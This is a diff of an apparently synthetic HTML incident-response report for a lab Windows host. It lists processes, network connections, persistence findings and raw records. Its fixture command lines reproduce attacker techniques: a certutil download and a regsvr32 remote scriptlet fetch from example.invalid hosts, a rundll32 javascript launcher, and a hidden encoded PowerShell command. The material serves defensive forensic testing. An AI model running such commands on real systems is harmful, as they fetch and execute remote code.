+<details><summary>explorer.exe · PID 400 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\explorer.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Windows\explorer.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:00 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-000000000578">Complete process evidence</a></details><details><summary>WINWORD.EXE · PID 410 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>&#34;C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE&#34;</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:01 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-000000000582">Complete process evidence</a></details><details><summary>powershell.exe · PID 420 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA= -WindowStyle Hidden</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:02 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-00000000058c">Complete process evidence</a></details><details><summary>cmd.exe · PID 421 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\cmd.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Windows\System32\cmd.exe /c echo &#34;Synthetic fixture only&#34;</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:03 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-00000000058d">Complete process evidence</a></details><details><summary>wscript.exe · PID 422 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\wscript.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Windows\System32\wscript.exe C:\IRSnapshotFixtures\example.vbs</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:04 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-00000000058e">Complete process evidence</a></details><details><summary>example-installer.exe · PID 430 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Users\ExampleUser\AppData\Local\Temp\example-installer.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Users\ExampleUser\AppData\Local\Temp\example-installer.exe --synthetic</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:05 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-000000000596">Complete process evidence</a></details><details><summary>example-agent.exe · PID 431 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Users\ExampleUser\AppData\Roaming\ExampleVendor\example-agent.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Users\ExampleUser\AppData\Roaming\ExampleVendor\example-agent.exe --synthetic</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:06 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-000000000597">Complete process evidence</a></details><details><summary>certutil.exe · PID 440 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\certutil.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Windows\System32\certutil.exe -urlcache -split -f https://downloads.example.invalid/sample.txt C:\IRSnapshotFixtures\sample.txt</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:07 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-0000000005a0">Complete process evidence</a></details><details><summary>rundll32.exe · PID 441 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\rundll32.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Windows\System32\rundll32.exe &#34;javascript:\&#34;..\mshtml,RunHTMLApplication\&#34;;/* inert synthetic marker */&#34;</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:08 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-0000000005a1">Complete process evidence</a></details><details><summary>regsvr32.exe · PID 442 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\regsvr32.exe</code></dd><dt>SHA-256 (file at this path)</dt><dd>This snapshot was made before file checks existed. No SHA-256 was recorded.</dd><dt>Command line</dt><dd><code>C:\Windows\System32\regsvr32.exe /s /n /u /i:https://scripts.example.invalid/example.sct scrobj.dll</code></dd><dt>Reported creation</dt><dd>2026-09-17 14:00:09 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd></dl><a href="#artifact-00000000-0000-0000-0000-0000000005a2">Complete process evidence</a></details>
 </section>
-<section id="network"><h2>Network ownership</h2><p>Snapshot PID associations are not historical ownership proof. Missing owners and temporal conflicts remain explicit.</p>
-<div class="table-wrap"><table class="network-table"><colgroup><col><col><col><col></colgroup><thead><tr><th scope="col">Connection</th><th scope="col">Local → remote</th><th scope="col">State / owning PID</th><th scope="col">Association status / process</th></tr></thead><tbody>
-<tr><td><a href="#artifact-00000000-0000-0000-0000-000000000003">tcp / ipv4</a></td><td><code>127.0.0.1:50000 → none</code></td><td>LISTEN / 420</td><td><span class="compact">pid_match</span><br><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></td></tr><tr><td><a href="#artifact-00000000-0000-0000-0000-00000000000b">tcp / ipv6</a></td><td><code>[fe80::1234%7]:50001 → [2001:db8::100]:443</code></td><td>ESTABLISHED / 9999</td><td><span class="compact">process_missing</span></td></tr>
+<section id="network"><h2>Appendix D. Network connections</h2><p>Each connection is matched to a program by its process ID at the time of collection. This does not prove who opened it.</p>
+<div class="table-wrap"><table class="network-table stack"><colgroup><col><col><col><col></colgroup><thead><tr><th scope="col">Connection</th><th scope="col">Local and remote address</th><th scope="col">State and PID</th><th scope="col">Matched program</th></tr></thead><tbody>
+<tr><td data-label="Connection"><a href="#artifact-00000000-0000-0000-0000-000000000003">tcp / ipv4</a></td><td data-label="Addresses"><code>127.0.0.1:50000 → none</code></td><td data-label="State and PID">LISTEN / 420</td><td data-label="Program"><span class="compact">Matched by process ID</span><br><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></td></tr><tr><td data-label="Connection"><a href="#artifact-00000000-0000-0000-0000-00000000000b">tcp / ipv6</a></td><td data-label="Addresses"><code>[fe80::1234%7]:50001 → [2001:db8::100]:443</code></td><td data-label="State and PID">ESTABLISHED / 9999</td><td data-label="Program"><span class="compact">Process missing</span></td></tr>
 </tbody></table></div>
 </section>
-<section id="persistence"><h2>Persistence</h2><h3>Persistence findings</h3><p><span class="status high">high</span> <a href="#finding-087fc8b0-f6eb-5e91-ab72-1f2040a3ac3a">Service executable in a user-writable directory</a> · IRS-R003</p><p><span class="status medium">medium</span> <a href="#finding-f176aa58-0223-573f-a24b-2b7b96172e38">Run-key target in a user-writable directory</a> · IRS-R001</p><p><span class="status medium">medium</span> <a href="#finding-b11b19bc-012b-59a9-bc56-0c61dc82687b">Scheduled-task target in AppData or TEMP</a> · IRS-R002</p>
+<section id="persistence"><h2>Appendix E. Startup items and services</h2><h3>Persistence findings</h3><p><span class="sev high">high</span> <a href="#finding-087fc8b0-f6eb-5e91-ab72-1f2040a3ac3a">Service executable in a user-writable directory</a> · IRS-R003</p><p><span class="sev medium">medium</span> <a href="#finding-f176aa58-0223-573f-a24b-2b7b96172e38">Startup entry runs a program from a user folder</a> · IRS-R001</p><p><span class="sev medium">medium</span> <a href="#finding-b11b19bc-012b-59a9-bc56-0c61dc82687b">Scheduled-task target in AppData or TEMP</a> · IRS-R002</p>
 <details><summary>Complete persistence entries inventory · 3 items</summary><h4>ExampleService</h4><pre>{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000007&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
@@ -367,7 +330,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;enabled&#34;: false,
   &#34;source_artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000006&#34;,
   &#34;action_index&#34;: 0
-}</pre></details><details><summary>Complete services inventory · 1 items</summary><h4>ExampleService</h4><pre>{
+}</pre></details><details><summary>Complete services inventory · 1 item</summary><h4>ExampleService</h4><pre>{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000005&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;services&#34;,
@@ -378,7 +341,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;startup_type&#34;: &#34;automatic&#34;,
   &#34;username&#34;: &#34;LocalSystem&#34;,
   &#34;pid&#34;: null
-}</pre></details><details><summary>Complete scheduled tasks inventory · 1 items</summary><h4>ExampleTask</h4><pre>{
+}</pre></details><details><summary>Complete scheduled tasks inventory · 1 item</summary><h4>ExampleTask</h4><pre>{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000006&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;scheduled_tasks&#34;,
@@ -417,17 +380,25 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ]
 }</pre></details>
 </section>
-<section id="timeline"><h2>Factual timeline</h2><p>UTC only. Reported times come from artifacts; observed times mark collection boundaries. No event is invented for missing timestamps.</p><div class="table-wrap"><table><thead><tr><th scope="col">Time (UTC)</th><th scope="col">Basis</th><th scope="col">Kind</th><th scope="col">Description / evidence</th></tr></thead><tbody>
-<tr><td>2026-09-17T12:00:00Z (UTC)</td><td>reported</td><td>boot</td><td>System boot time<br><a href="#artifact-00000000-0000-0000-0000-000000000001">00000000-0000-0000-0000-000000000001</a></td></tr><tr><td>2026-09-17T14:00:00Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: explorer.exe (PID 400)<br><a href="#artifact-00000000-0000-0000-0000-000000000578">00000000-0000-0000-0000-000000000578</a></td></tr><tr><td>2026-09-17T14:00:01Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: WINWORD.EXE (PID 410)<br><a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a></td></tr><tr><td>2026-09-17T14:00:02Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: powershell.exe (PID 420)<br><a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a></td></tr><tr><td>2026-09-17T14:00:03Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: cmd.exe (PID 421)<br><a href="#artifact-00000000-0000-0000-0000-00000000058d">00000000-0000-0000-0000-00000000058d</a></td></tr><tr><td>2026-09-17T14:00:04Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: wscript.exe (PID 422)<br><a href="#artifact-00000000-0000-0000-0000-00000000058e">00000000-0000-0000-0000-00000000058e</a></td></tr><tr><td>2026-09-17T14:00:05Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: example-installer.exe (PID 430)<br><a href="#artifact-00000000-0000-0000-0000-000000000596">00000000-0000-0000-0000-000000000596</a></td></tr><tr><td>2026-09-17T14:00:06Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: example-agent.exe (PID 431)<br><a href="#artifact-00000000-0000-0000-0000-000000000597">00000000-0000-0000-0000-000000000597</a></td></tr><tr><td>2026-09-17T14:00:07Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: certutil.exe (PID 440)<br><a href="#artifact-00000000-0000-0000-0000-0000000005a0">00000000-0000-0000-0000-0000000005a0</a></td></tr><tr><td>2026-09-17T14:00:08Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: rundll32.exe (PID 441)<br><a href="#artifact-00000000-0000-0000-0000-0000000005a1">00000000-0000-0000-0000-0000000005a1</a></td></tr><tr><td>2026-09-17T14:00:09Z (UTC)</td><td>reported</td><td>process_start</td><td>Process started: regsvr32.exe (PID 442)<br><a href="#artifact-00000000-0000-0000-0000-0000000005a2">00000000-0000-0000-0000-0000000005a2</a></td></tr><tr><td>2026-09-17T14:05:00Z (UTC)</td><td>observed</td><td>collection_start</td><td>Collection started</td></tr><tr><td>2026-09-17T14:05:10Z (UTC)</td><td>observed</td><td>collection_end</td><td>Collection finished</td></tr>
-</tbody></table></div><p class="note">A point-in-time snapshot cannot reconstruct exited processes or past connections. Scheduled trigger boundaries remain raw task evidence and are not execution events.</p>
+<section id="defender"><h2>Appendix F. Microsoft Defender</h2><p>Microsoft Defender: this snapshot was made before Defender checks existed.</p>
+
 </section>
-<section id="issues"><h2>Collection and analysis issues</h2><h3>Collection issues</h3>
+<section id="files"><h2>Appendix G. Files</h2>
+
+<p>This snapshot was made before file checks existed. No SHA-256 was recorded.</p>
+
+</section>
+<section id="timeline"><h2>Appendix H. Event timeline</h2><p>All times are in UTC. Reported times come from Windows. Observed times mark the start and end of the collection. Records without a time are not listed.</p><div class="table-wrap"><table class="stack time"><thead><tr><th scope="col">Time (UTC)</th><th scope="col">Basis</th><th scope="col">Kind</th><th scope="col">Event and record</th></tr></thead><tbody>
+<tr><td data-label="Time (UTC)">2026-09-17 12:00:00</td><td data-label="Basis">Reported</td><td data-label="Kind">Windows started</td><td data-label="Event">System boot time<br><a href="#artifact-00000000-0000-0000-0000-000000000001">00000000-0000-0000-0000-000000000001</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:00</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: explorer.exe (PID 400)<br><a href="#artifact-00000000-0000-0000-0000-000000000578">00000000-0000-0000-0000-000000000578</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:01</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: WINWORD.EXE (PID 410)<br><a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:02</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: powershell.exe (PID 420)<br><a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:03</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: cmd.exe (PID 421)<br><a href="#artifact-00000000-0000-0000-0000-00000000058d">00000000-0000-0000-0000-00000000058d</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:04</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: wscript.exe (PID 422)<br><a href="#artifact-00000000-0000-0000-0000-00000000058e">00000000-0000-0000-0000-00000000058e</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:05</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: example-installer.exe (PID 430)<br><a href="#artifact-00000000-0000-0000-0000-000000000596">00000000-0000-0000-0000-000000000596</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:06</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: example-agent.exe (PID 431)<br><a href="#artifact-00000000-0000-0000-0000-000000000597">00000000-0000-0000-0000-000000000597</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:07</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: certutil.exe (PID 440)<br><a href="#artifact-00000000-0000-0000-0000-0000000005a0">00000000-0000-0000-0000-0000000005a0</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:08</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: rundll32.exe (PID 441)<br><a href="#artifact-00000000-0000-0000-0000-0000000005a1">00000000-0000-0000-0000-0000000005a1</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:00:09</td><td data-label="Basis">Reported</td><td data-label="Kind">Program started</td><td data-label="Event">Process started: regsvr32.exe (PID 442)<br><a href="#artifact-00000000-0000-0000-0000-0000000005a2">00000000-0000-0000-0000-0000000005a2</a></td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:05:00</td><td data-label="Basis">Observed</td><td data-label="Kind">Collection started</td><td data-label="Event">Collection started</td></tr><tr><td data-label="Time (UTC)">2026-09-17 14:05:10</td><td data-label="Basis">Observed</td><td data-label="Kind">Collection finished</td><td data-label="Event">Collection finished</td></tr>
+</tbody></table></div><p>A snapshot of one moment cannot show programs that had already ended or past connections. Planned task times are not listed, because they do not prove that a task ran.</p>
+</section>
+<section id="issues"><h2>Appendix I. Collection and analysis issues</h2><h3>Collection issues</h3>
 
 <p>No collection issues recorded.</p><h3>Analysis issues</h3>
 <p>No analysis issues recorded.</p>
 </section>
-<section id="raw"><h2>Raw evidence</h2><p class="muted">Literal captured fields. Null means unavailable or inapplicable; inventory is bounded by collection scope. Artifact strings are evidence, never active external links.</p>
-<h3>system · 1 items</h3><details id="artifact-00000000-0000-0000-0000-000000000001"><summary>system · 00000000-0000-0000-0000-000000000001</summary><pre>{
+<section id="raw"><h2>Appendix J. Source records</h2><p class="muted">The complete records as captured. A null value means that the field was not available or does not apply. Snapshot schema 1.0, analysis schema 1.2.</p><p class="paper">On paper, only the number of records is shown. The records are in the HTML report.</p>
+<h3>System: 1 record</h3><details><summary>System information <span class="muted">· 00000000-0000-0000-0000-000000000001</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000001">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000001&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;system&#34;,
@@ -439,7 +410,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;collector_username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;collector_sid&#34;: &#34;S-1-5-21-100-200-300-1001&#34;,
   &#34;elevated&#34;: false
-}</pre></details><h3>processes · 10 items</h3><details id="artifact-00000000-0000-0000-0000-000000000578"><summary>processes · 00000000-0000-0000-0000-000000000578</summary><pre>{
+}</pre></details><h3>Processes: 10 records</h3><details><summary>explorer.exe (PID 400) <span class="muted">· 00000000-0000-0000-0000-000000000578</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000578">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000578&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -452,7 +423,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:00Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-000000000582"><summary>processes · 00000000-0000-0000-0000-000000000582</summary><pre>{
+}</pre></details><details><summary>WINWORD.EXE (PID 410) <span class="muted">· 00000000-0000-0000-0000-000000000582</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000582">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000582&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -465,7 +436,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:01Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-00000000058c"><summary>processes · 00000000-0000-0000-0000-00000000058c</summary><pre>{
+}</pre></details><details><summary>powershell.exe (PID 420) <span class="muted">· 00000000-0000-0000-0000-00000000058c</span></summary><pre id="artifact-00000000-0000-0000-0000-00000000058c">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-00000000058c&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -483,7 +454,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:02Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-00000000058d"><summary>processes · 00000000-0000-0000-0000-00000000058d</summary><pre>{
+}</pre></details><details><summary>cmd.exe (PID 421) <span class="muted">· 00000000-0000-0000-0000-00000000058d</span></summary><pre id="artifact-00000000-0000-0000-0000-00000000058d">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-00000000058d&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -499,7 +470,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:03Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-00000000058e"><summary>processes · 00000000-0000-0000-0000-00000000058e</summary><pre>{
+}</pre></details><details><summary>wscript.exe (PID 422) <span class="muted">· 00000000-0000-0000-0000-00000000058e</span></summary><pre id="artifact-00000000-0000-0000-0000-00000000058e">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-00000000058e&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -513,7 +484,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:04Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-000000000596"><summary>processes · 00000000-0000-0000-0000-000000000596</summary><pre>{
+}</pre></details><details><summary>example-installer.exe (PID 430) <span class="muted">· 00000000-0000-0000-0000-000000000596</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000596">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000596&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -527,7 +498,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:05Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-000000000597"><summary>processes · 00000000-0000-0000-0000-000000000597</summary><pre>{
+}</pre></details><details><summary>example-agent.exe (PID 431) <span class="muted">· 00000000-0000-0000-0000-000000000597</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000597">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000597&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -541,7 +512,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:06Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-0000000005a0"><summary>processes · 00000000-0000-0000-0000-0000000005a0</summary><pre>{
+}</pre></details><details><summary>certutil.exe (PID 440) <span class="muted">· 00000000-0000-0000-0000-0000000005a0</span></summary><pre id="artifact-00000000-0000-0000-0000-0000000005a0">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-0000000005a0&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -559,7 +530,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:07Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-0000000005a1"><summary>processes · 00000000-0000-0000-0000-0000000005a1</summary><pre>{
+}</pre></details><details><summary>rundll32.exe (PID 441) <span class="muted">· 00000000-0000-0000-0000-0000000005a1</span></summary><pre id="artifact-00000000-0000-0000-0000-0000000005a1">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-0000000005a1&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -573,7 +544,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:08Z&#34;
-}</pre></details><details id="artifact-00000000-0000-0000-0000-0000000005a2"><summary>processes · 00000000-0000-0000-0000-0000000005a2</summary><pre>{
+}</pre></details><details><summary>regsvr32.exe (PID 442) <span class="muted">· 00000000-0000-0000-0000-0000000005a2</span></summary><pre id="artifact-00000000-0000-0000-0000-0000000005a2">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-0000000005a2&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;processes&#34;,
@@ -591,7 +562,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ],
   &#34;username&#34;: &#34;EXAMPLE-LAB\\ExampleUser&#34;,
   &#34;created_at&#34;: &#34;2026-09-17T14:00:09Z&#34;
-}</pre></details><h3>network · 2 items</h3><details id="artifact-00000000-0000-0000-0000-000000000003"><summary>network · 00000000-0000-0000-0000-000000000003</summary><pre>{
+}</pre></details><h3>Network: 2 records</h3><details><summary>TCP 127.0.0.1:50000, listening <span class="muted">· 00000000-0000-0000-0000-000000000003</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000003">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000003&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;network&#34;,
@@ -604,7 +575,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;remote&#34;: null,
   &#34;state&#34;: &#34;LISTEN&#34;,
   &#34;owning_pid&#34;: 420
-}</pre></details><details id="artifact-00000000-0000-0000-0000-00000000000b"><summary>network · 00000000-0000-0000-0000-00000000000b</summary><pre>{
+}</pre></details><details><summary>TCP [fe80::1234%7]:50001 to [2001:db8::100]:443 <span class="muted">· 00000000-0000-0000-0000-00000000000b</span></summary><pre id="artifact-00000000-0000-0000-0000-00000000000b">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-00000000000b&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;network&#34;,
@@ -620,7 +591,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   },
   &#34;state&#34;: &#34;ESTABLISHED&#34;,
   &#34;owning_pid&#34;: 9999
-}</pre></details><h3>users · 1 items</h3><details id="artifact-00000000-0000-0000-0000-000000000004"><summary>users · 00000000-0000-0000-0000-000000000004</summary><pre>{
+}</pre></details><h3>Users: 1 record</h3><details><summary>ExampleUser <span class="muted">· 00000000-0000-0000-0000-000000000004</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000004">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000004&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;users&#34;,
@@ -632,7 +603,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;session_name&#34;: null,
   &#34;logged_in_at&#34;: null,
   &#34;member_of_sid&#34;: null
